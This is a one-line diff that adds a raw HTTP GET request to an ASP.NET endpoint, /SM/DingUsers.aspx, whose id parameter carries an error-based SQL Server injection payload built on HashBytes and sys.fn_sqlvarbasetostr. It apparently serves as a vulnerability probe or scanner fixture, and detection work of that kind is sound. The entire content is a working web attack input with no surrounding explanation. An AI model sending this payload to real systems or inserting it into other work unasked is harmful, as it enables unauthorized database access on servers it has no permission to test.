@@ -1,0 +1,1 @@
+GET /SM/DingUsers.aspx?id=1%20and%201=sys.fn_sqlvarbasetostr(HashBytes('MD5','fisjfqtm'))--+ HTTP/1.1
